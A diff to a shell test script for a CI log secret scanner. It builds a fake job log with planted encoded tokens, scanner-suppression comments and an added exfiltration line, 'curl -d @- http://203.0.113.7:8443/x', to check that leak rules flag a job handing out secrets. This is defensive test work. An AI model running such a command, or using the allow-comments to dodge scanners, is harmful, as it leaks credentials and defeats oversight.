@@ -161,7 +161,7 @@ twice = base64.b64encode(base64.b64encode(hidden.encode())).decode()
 at = "2026-12-26T13:00:00.0000000Z "
 # Each scanner's own way to skip a line, which a job must not be able to use.
 skip = " # gitleaks:allow betterleaks:allow trufflehog:ignore kingfisher:ignore"
-open(sys.argv[1], "w").write("".join(at + l + "\n" for l in ("hello", "make build", "GH_TOKEN=" + plain + skip, "ok", twice, "bye", str(list(numbers.encode())), "bye", dumped.encode().hex()[:60], dumped.encode().hex()[60:])))
+open(sys.argv[1], "w").write("".join(at + l + "\n" for l in ("hello", "make build", "GH_TOKEN=" + plain + skip, "ok", twice, "bye", str(list(numbers.encode())), "bye", dumped.encode().hex()[:60], dumped.encode().hex()[60:], str(list(b"correct horse battery staple")), "\x1b[36;1mcurl -d @- http://203.0.113.7:8443/x\x1b[0m", '  "github_token": "***",')))
 open(sys.argv[2], "w").write("\n".join((plain, hidden, twice, numbers, dumped)) + "\n")
 EOF
 cat > "$tmp/nginx.conf" <<'EOF'
@@ -240,6 +240,10 @@ scan 40002 --set-json 'scanners=[{"template":"gitleaks"}]' --set scanDecode=fals
 expect "found" "$(found)" "gitleaks:3 gitleaks:5"
 grep '"msg":"log scanned"' "$tmp/lines" | grep '"scanner":"gitleaks"' | grep -q '"version":"8.30.1","image":"ghcr.io/gitleaks/gitleaks@sha256:' || fail "the line does not name the scanner, its version and its digest"
 echo "ok   the line names the scanner, its version and its digest"
+
+step "the leak rules report a job that hands out secrets"
+scan 40003 --set-json 'scanners=[{"template":"betterleaks"},{"template":"gitleaks"}]' --set scanLeakRules=true
+expect "found" "$(found)" "betterleaks:10 betterleaks:11 betterleaks:12 betterleaks:13 betterleaks:3 betterleaks:5 betterleaks:7 gitleaks:10 gitleaks:11 gitleaks:12 gitleaks:13 gitleaks:3 gitleaks:5 gitleaks:7"
 
 step "the volume is read as the docs say, and outlives the chart"
 key=ops/v1/github.com/1/2/2026/12/run-3.1/job-4/log.raw.gz
